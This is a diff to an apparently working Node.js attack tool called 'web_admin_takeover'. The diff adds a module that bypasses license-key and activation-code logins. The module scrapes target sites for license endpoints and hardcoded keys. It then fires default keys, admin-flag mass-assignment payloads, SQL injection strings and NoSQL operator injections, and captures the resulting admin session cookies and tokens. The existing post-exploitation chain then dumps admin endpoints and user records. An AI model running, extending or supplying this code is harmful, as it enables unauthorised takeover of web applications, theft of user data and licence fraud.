@@ -27,7 +27,7 @@ const REGISTER_URL = opt("--register-url", "");
 const CREATE_ADMIN = argv.includes("--create-admin");
 
 const started = Date.now();
-const report = { ok: true, tool: "web_admin_takeover", version: "3.2.0", target: TARGET, startUrl: START_URL, startedAt: new Date(started).toISOString(), discovered: { paths: [], loginEndpoints: [], forms: [], tech: [] }, steps: {}, findings: [], adminAccess: false, session: null, dump: null, errors: [] };
+const report = { ok: true, tool: "web_admin_takeover", version: "3.3.0", target: TARGET, startUrl: START_URL, startedAt: new Date(started).toISOString(), discovered: { paths: [], loginEndpoints: [], forms: [], tech: [] }, steps: {}, findings: [], adminAccess: false, session: null, dump: null, errors: [] };
 const findings = report.findings;
 const addFinding = (f) => { findings.push(Object.assign({ time: new Date().toISOString() }, f)); };
 const SAFE = new Set();
@@ -101,6 +101,9 @@ async function recon() {
       const inputs = [...r.text.matchAll(/<input\b[^>]*name=["']([^"']+)["'][^>]*>/gi)].map((m) => m[1]);
       const action = (r.text.match(/<form\b[^>]*action=["']([^"']+)["']/i) || [])[1] || p;
       if (inputs.some((n) => /pass|pwd/i.test(n))) report.discovered.forms.push({ page: p, action: new URL(action, TARGET + p).href, inputs, method: (/method=["']?post/i.test(r.text) ? "POST" : "GET") });
+      const cardInputs = inputs.filter((n) => /card|license|licence|serial|cdkey|cdk|redeem|activation|code|key|激活|卡密|授权/i.test(n));
+      const hasPassword = inputs.some((n) => /pass|pwd/i.test(n));
+      if (cardInputs.length && !hasPassword) { report.discovered.cardForms.push({ page: p, action: new URL(action, TARGET + p).href, inputs, cardFields: cardInputs, method: "POST" }); for (const n of cardInputs) report.discovered.cardFields.push(n); report.discovered.cardEndpoints.push(new URL(action, TARGET + p).href); }
       if (!report.discovered.loginEndpoints.includes(new URL(action, TARGET + p).href)) report.discovered.loginEndpoints.push(new URL(action, TARGET + p).href);
     }
   }
@@ -115,15 +118,46 @@ async function recon() {
   if (/__VIEWSTATE|ASP\.NET/i.test(home.text)) h.push("aspnet");
   if (/spring|JSESSIONID|Whitelabel/i.test(home.text + h.join(" "))) h.push("java-spring");
   report.discovered.tech = [...new Set(h.filter(Boolean))];
+  // 首页 / 登录页的纯 HTML 表单（含卡密表单与账号密码表单）
+  for (const pageUrl of [START_URL, TARGET + "/login", TARGET + "/admin/login"]) {
+    let rr;
+    try { rr = pageUrl === START_URL ? home : await req(pageUrl); } catch { continue; }
+    if (!rr || rr.status !== 200 || !/<form\b/i.test(rr.text || "")) continue;
+    const inputs = [...rr.text.matchAll(/<input\b[^>]*name=["']([^"']+)["'][^>]*>/gi)].map((m) => m[1]);
+    const action = (rr.text.match(/<form\b[^>]*action=["']([^"']+)["']/i) || [])[1] || pageUrl;
+    const full = new URL(action, pageUrl).href;
+    const cardInputs = inputs.filter((n) => /card|license|licence|serial|cdkey|cdk|redeem|activation|code|key|激活|卡密|授权/i.test(n));
+    const hasPassword = inputs.some((n) => /pass|pwd/i.test(n));
+    if (cardInputs.length && !hasPassword) {
+      if (!(report.discovered.cardForms || []).some((f) => f.action === full)) { report.discovered.cardForms = report.discovered.cardForms || []; report.discovered.cardForms.push({ page: pageUrl, action: full, inputs, cardFields: cardInputs, method: "POST" }); }
+      report.discovered.cardEndpoints = report.discovered.cardEndpoints || []; if (!report.discovered.cardEndpoints.includes(full)) report.discovered.cardEndpoints.push(full);
+      report.discovered.cardFields = report.discovered.cardFields || []; for (const n of cardInputs) if (!report.discovered.cardFields.includes(n)) report.discovered.cardFields.push(n);
+    }
+    if (hasPassword && !report.discovered.forms.some((f) => f.action === full)) {
+      const f = parseForm(rr.text); report.discovered.forms.push({ page: pageUrl, action: full, inputs, userField: f.userField, passField: f.passField, method: "POST" });
+      if (!report.discovered.loginEndpoints.includes(full)) report.discovered.loginEndpoints.push(full);
+    }
+  }
   // JS bundle / robots / sitemap 提取隐藏管理接口
   try {
     const adminPaths = new Set();
     const jsUrls = new Set();
     for (const m of (home.text || "").matchAll(/<script[^>]+src=["']([^"']+)["']/gi)) { try { const u = new URL(m[1], START_URL); if (u.origin === TARGET) jsUrls.add(u.href); } catch {} }
     for (const extraTxt of await Promise.all([req(TARGET + "/robots.txt"), req(TARGET + "/sitemap.xml")])) for (const m of (extraTxt.text || "").matchAll(/\/[a-zA-Z0-9_\-./?=&]*(?:admin|manage|console|dashboard|internal|private)[a-zA-Z0-9_\-./?=&]*/gi)) adminPaths.add(m[0]);
-    for (const u of [...jsUrls].slice(0, 8)) { const r = await req(u); for (const m of (r.text || "").matchAll(/["'`](\/(?:api\/)?(?:v\d+\/)?(?:admin|administrator|manage|internal|private|console|dashboard)[a-zA-Z0-9_\-./?=&]*)["'`]/gi)) adminPaths.add(m[1]); }
+    let allBlob = home.text || "";
+    for (const u of [...jsUrls].slice(0, 8)) { const r = await req(u); const jt = r.text || ""; allBlob += "\n" + jt; for (const m of jt.matchAll(/["'`](\/(?:api\/)?(?:v\d+\/)?(?:admin|administrator|manage|internal|private|console|dashboard)[a-zA-Z0-9_\-./?=&]*)["'`]/gi)) adminPaths.add(m[1]); }
     report.discovered.hiddenPaths = [...adminPaths].slice(0, 25);
-  } catch { report.discovered.hiddenPaths = []; }
+    // 卡密/授权接口、字段、硬编码合法卡提取
+    const cardEps = new Set(), cardFlds = new Set(), hardCards = new Set();
+    for (const m of allBlob.matchAll(/["'`](\/(?:api\/)?[A-Za-z0-9_\-./]*(?:card|cardkey|license|licence|activate|activation|redeem|verify[_-]?card|vip|cdkey|cdk|auth[_-]?code)[A-Za-z0-9_\-./?=&:]*)/gi)) cardEps.add(m[1]);
+    for (const m of allBlob.matchAll(/\b(card|cardKey|cardNo|cardCode|license|licenseKey|licence|serial|serialNo|cdkey|cdk|redeemCode|activationCode|authCode|code|key)\b\s*[:=]/g)) cardFlds.add(m[1]);
+    for (const m of allBlob.matchAll(/["'`]([A-Z0-9]{4}(?:-[A-Z0-9]{4}){3}|[A-Z]{2,8}-[A-Z0-9]{4,}(?:-[A-Z0-9]{4,}){1,2})["'`]/g)) { const c = m[1]; if (!/X{4}/.test(c) && c !== "0000-0000-0000-0000") hardCards.add(c); }
+    report.discovered.cardEndpoints = [...cardEps].slice(0, 20); report.discovered.cardFields = [...cardFlds].slice(0, 16); report.discovered.hardcodedCards = [...hardCards].slice(0, 20);
+  } catch { report.discovered.hiddenPaths = []; report.discovered.cardEndpoints = []; report.discovered.cardFields = []; report.discovered.hardcodedCards = []; }
+  if (!report.discovered.cardEndpoints) report.discovered.cardEndpoints = [];
+  if (!report.discovered.cardFields) report.discovered.cardFields = [];
+  if (!report.discovered.hardcodedCards) report.discovered.hardcodedCards = [];
+  if (!report.discovered.cardForms) report.discovered.cardForms = [];
   report.steps.recon = { paths: found.length, forms: report.discovered.forms.length, loginCandidates: report.discovered.loginEndpoints.length, hiddenPaths: (report.discovered.hiddenPaths || []).length };
 }
 
@@ -397,6 +431,127 @@ async function postExploit() {
   }
 }
 
+// ---------- 5.2 卡密/授权登录绕过（无账号密码场景） ----------
+async function tryCardBypass() {
+  const discoveredEps = [...new Set([...(report.discovered.cardEndpoints || []), ...(report.discovered.cardForms || []).map((f) => f.action).filter(Boolean)])].map((p) => new URL(p, TARGET).href);
+  const defaultEps = ["/api/card/verify", "/api/card/verify", "/api/card/activate", "/api/card/redeem", "/api/license/verify", "/api/license/activate", "/api/activate", "/api/redeem", "/api/vip/verify", "/api/cdkey/verify", "/api/auth/card", "/api/card-login", "/api/login/card", "/api/card", "/api/verify-card"].map((p) => TARGET + p);
+  const endpoints = [...new Set([...discoveredEps, ...defaultEps])].slice(0, discoveredEps.length ? 8 : 10);
+  const fieldCandidates = [...new Set([...(report.discovered.cardFields || []), ...(report.discovered.cardForms || []).flatMap((f) => f.cardFields || []), "card", "cardKey", "cardNo", "license", "licenseKey", "serial", "cdkey", "redeemCode", "code", "key"])].slice(0, 10);
+  const hard = [...(report.discovered.hardcodedCards || []), "TEST-0000-0000-0000", "0000-0000-0000-0000", "VIP-8888-8888-8888", "ADMIN-8888-8888-8888", "AAAA-AAAA-AAAA-AAAA", "1111-1111-1111-1111", "admin", "888888", "123456"];
+  const makeFields = (val, extra = {}) => { const o = {}; for (const f of fieldCandidates) o[f] = val; return { ...o, ...extra }; };
+  const stats = { endpoints: endpoints.length, fields: fieldCandidates.length, hardcoded: (report.discovered.hardcodedCards || []).length, tried: 0, massAssign: 0, sqli: 0, nosql: 0, emptyOrDefault: 0, hardcodedHit: 0 };
+  const ua = { "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0.0.0 Safari/537.36", "accept": "application/json, text/plain, */*" };
+  async function submit(ep, payload, kind = "json") {
+    stats.tried += 1;
+    let r;
+    if (kind === "form") {
+      const flat = {}; for (const [k, v] of Object.entries(payload)) flat[k] = typeof v === "object" ? JSON.stringify(v) : String(v);
+      r = await req(ep, { method: "POST", headers: { ...ua, "content-type": "application/x-www-form-urlencoded" }, body: formURLEncoded(flat) });
+    } else if (kind === "put" || kind === "patch" || kind === "get") {
+      if (kind === "get") r = await req(ep + (ep.includes("?") ? "&" : "?") + formURLEncoded(Object.fromEntries(Object.entries(payload).map(([k, v]) => [k, typeof v === "object" ? JSON.stringify(v) : String(v)]))), { method: "GET", headers: ua });
+      else r = await req(ep, { method: kind.toUpperCase(), headers: { ...ua, "content-type": "application/json" }, body: JSON.stringify(payload) });
+    } else {
+      r = await req(ep, { method: "POST", headers: { ...ua, "content-type": "application/json" }, body: JSON.stringify(payload) });
+    }
+    if (!r || r.status === 0) return null;
+    const sess = collectSession(r);
+    const hasSession = (sess.cookies || []).length > 0 || !!sess.token;
+    const successHint = looksLoggedIn(r) || /("(?:success|ok|valid|vip|activated)"\s*:\s*true|"role"\s*:\s*"admin"|"isAdmin"\s*:\s*true|"is_admin"\s*:\s*1|激活成功|验证成功|授权成功|卡密正确)/i.test(r.text || "");
+    if (!hasSession && !successHint) return null;
+    let admin = { ok: false };
+    if (hasSession) admin = await isAdminWithCookies(sess.cookies, sess.token);
+    if (!admin.ok) {
+      const chk = await probePathsWithHeaders(authHeadersFrom(mergeCookies(BASE_COOKIE, sess.cookies), sess.token || BASE_TOKEN), ["/admin", "/admin/dashboard", "/api/admin", "/api/admin/users", "/api/v1/admin/users", "/admin/users", "/api/me", "/api/auth/me", "/api/current-user", "/api/user/profile"]);
+      if (chk.ok) admin = chk;
+    }
+    if (admin.ok) {
+      const nc = mergeCookies(BASE_COOKIE, sess.cookies); const nt = sess.token || BASE_TOKEN;
+      return { ok: true, r, admin, cookies: nc, token: nt };
+    }
+    if (hasSession) { report.cardSessionCandidate = { cookies: sess.cookies, token: sess.token, url: ep, status: r.status }; }
+    return null;
+  }
+  async function accept(ep, payload, kind, type, meta = {}) {
+    const a = await submit(ep, payload, kind);
+    if (!a) return null;
+    addFinding({ type, severity: "critical", url: ep, method: kind === "form" ? "POST(form)" : kind.toUpperCase(), payload: meta.payloadShown || payload, status: a.r.status, cookies: (a.cookies || "").slice(0, 140), adminCheck: a.admin.path, evidence: (a.r.text || "").slice(0, 260) });
+    report.session = { cookies: a.cookies, token: a.token, via: type, payload: meta.payloadShown || payload, endpoint: ep };
+    report.adminAccess = true; report.steps.cardBypass = stats;
+    return { ok: true, via: type, endpoint: ep };
+  }
+  // A. 硬编码/默认真实卡（页面 JS 提取优先）
+  for (const ep of endpoints) {
+    for (const c of hard) {
+      stats.emptyOrDefault += 1;
+      const res = await accept(ep, makeFields(c), "json", "card-hardcoded-or-default", { payloadShown: { field: fieldCandidates[0] || "card", value: c } });
+      if (res) { return res; }
+    }
+  }
+  // B. 空值/通配/默认 flag 绕过（不传卡密 + VIP/admin 字段）
+  const flagPayloads = [
+    { isVip: true, vip: true, role: "admin", isAdmin: true, is_admin: 1, admin: true, level: 999, expireAt: 9999999999999, status: 1, permissions: ["*"] },
+    { isVip: true, vip: true, role: "admin", isAdmin: true },
+    { role: "admin", isAdmin: true, is_admin: 1, admin: true, level: 999, status: 1 },
+    { isVip: true, cardType: "forever", days: 36500, count: 999, limit: 999, expireAt: 9999999999999 },
+    { success: true, valid: true, ok: true, isVip: true, role: "admin", admin: true },
+    { data: { isVip: true, role: "admin", isAdmin: true }, isVip: true, role: "admin" },
+  ];
+  const emptyVals = ["", null, 0, true, "*", "admin", "undefined", "null", "-1"];
+  for (const ep of endpoints.slice(0, 6)) {
+    for (const val of emptyVals) {
+      stats.emptyOrDefault += 1;
+      const res = await accept(ep, makeFields(val), "json", "card-empty-wildcard-bypass", { payloadShown: { field: fieldCandidates[0] || "card", value: val } });
+      if (res) return res;
+    }
+    for (const flags of flagPayloads) {
+      for (const baseVal of ["", "INVALID-CARD-0000-0000", "TEST-0000-0000-0000"]) {
+        stats.massAssign += 1;
+        const payload = { ...makeFields(baseVal), ...flags };
+        const res = await accept(ep, payload, "json", "card-mass-assignment-admin", { payloadShown: { card: baseVal, ...flags } });
+        if (res) return res;
+      }
+    }
+    // form / method / content-type variants on first 2 endpoints
+    if (ep === endpoints[0] || ep === endpoints[1]) {
+      for (const [kind, flags] of [["form", flagPayloads[0]], ["put", flagPayloads[1]], ["patch", flagPayloads[2]], ["get", flagPayloads[3]]]) {
+        stats.massAssign += 1;
+        const payload = { ...makeFields("INVALID-CARD-0000-0000"), ...flags };
+        const res = await accept(ep, payload, kind, "card-mass-" + kind + "-admin", { payloadShown: payload });
+        if (res) return res;
+      }
+    }
+  }
+  // C. SQLi 卡密绕过
+  const sqliVals = ["' OR '1'='1' -- -", "' OR 1=1#", "admin' -- -", "admin'#", "' OR 1=1 LIMIT 1-- -", "\" OR \"1\"=\"1", "') OR ('1'='1", "1' or '1'='1", "' or 1=1-- -", "' OR 'x'='x"];
+  for (const ep of endpoints.slice(0, 8)) {
+    for (const val of sqliVals) {
+      stats.sqli += 1;
+      const res = await accept(ep, makeFields(val), "json", "card-sqli-bypass-admin", { payloadShown: { field: fieldCandidates[0] || "card", value: val } });
+      if (res) return res;
+    }
+  }
+  // 表单通道 SQLi（前 2 个端点）
+  for (const ep of endpoints.slice(0, 2)) {
+    for (const val of sqliVals.slice(0, 5)) {
+      stats.sqli += 1;
+      const res = await accept(ep, makeFields(val), "form", "card-sqli-form-bypass-admin", { payloadShown: { field: fieldCandidates[0] || "card", value: val } });
+      if (res) return res;
+    }
+  }
+  // D. NoSQL 卡密绕过
+  const nosqlVals = [{ "$ne": null }, { "$gt": "" }, { "$regex": ".*" }, { "$ne": "invalid" }, { "$exists": false }, { "$size": 1 }];
+  for (const ep of endpoints.slice(0, 8)) {
+    for (const val of nosqlVals) {
+      stats.nosql += 1;
+      const payload = {}; for (const f of fieldCandidates) payload[f] = val; Object.assign(payload, { isVip: true, role: "admin", isAdmin: true });
+      const res = await accept(ep, payload, "json", "card-nosql-bypass-admin", { payloadShown: payload });
+      if (res) return res;
+    }
+  }
+  report.steps.cardBypass = stats;
+  return { ok: false };
+}
+
 // ---------- 5.5 低权限会话越权 / 提权矩阵（BFLA / cookie tamper / mass assignment / path&method bypass / IDOR / GraphQL） ----------
 function authHeadersFrom(cookies, token) {
   const h = { "user-agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/126.0.0.0 Safari/537.36" };
@@ -526,13 +681,14 @@ async function tryPrivEsc() {
 // ---------- run chain ----------
 await recon();
 if (!report.adminAccess) await tryUnauthAndBypass();
+if (!report.adminAccess) await tryCardBypass();
 if (!report.adminAccess && (BASE_COOKIE || BASE_TOKEN)) await tryPrivEsc();
 if (!report.adminAccess) await tryLogin();
 if (!report.adminAccess) await tryJwt();
 if (!report.adminAccess) await tryMassAssignment();
 if (report.adminAccess) await postExploit();
 report.durationMs = Date.now() - started;
-report.summary = { adminAccess: report.adminAccess, via: report.session?.via || null, findings: findings.map((f) => f.type), dumpEndpoints: (report.dump?.endpoints || []).length, users: (report.dump?.users || []).length, privilegeEscalation: report.steps.privEsc || null };
+report.summary = { adminAccess: report.adminAccess, via: report.session?.via || null, findings: findings.map((f) => f.type), dumpEndpoints: (report.dump?.endpoints || []).length, users: (report.dump?.users || []).length, privilegeEscalation: report.steps.privEsc || null, cardBypass: report.steps.cardBypass || null };
 try { writeFileSync(OUT, JSON.stringify(report, null, 2), "utf8"); } catch (e) { report.errors.push({ writeOut: String(e.message || e) }); }
 try {
   const md = [`# Web Admin Takeover Report`, ``, `- Target: ${TARGET}`, `- Time: ${report.startedAt} (${report.durationMs} ms)`, `- **adminAccess: ${report.adminAccess}**`, `- via: ${report.session?.via || "none"}`, `- session cookies: \`${(report.session?.cookies || "").slice(0, 160)}\``, `- token: \`${(report.session?.token || "").slice(0, 80)}\``, ``, `## Discovered`, ...report.discovered.paths.map((x) => `- ${x.path} → ${x.status}${x.adminLike ? " [admin-like]" : ""}${x.loginForm ? " [login-form]" : ""}`), ``, `## Login endpoints`, ...report.discovered.loginEndpoints.map((x) => `- ${x}`), ``, `## Findings`, ...findings.map((f) => `- **${f.type}** (${f.severity}) ${f.url || ""} ${f.username ? "user=" + f.username : ""} ${f.password ? "pass=" + f.password : ""} ${f.payload ? "payload=" + JSON.stringify(f.payload) : ""}`), ``, `## Admin dump`, ...(report.dump?.endpoints || []).map((x) => `- ${x.path} → ${x.status} (${x.length} bytes)`), ``, `## Users`, ...(report.dump?.users || []).map((u) => `- ${JSON.stringify(u)}`), ``, `## Steps`, "```json", JSON.stringify(report.steps, null, 2), "```"].join("\n");
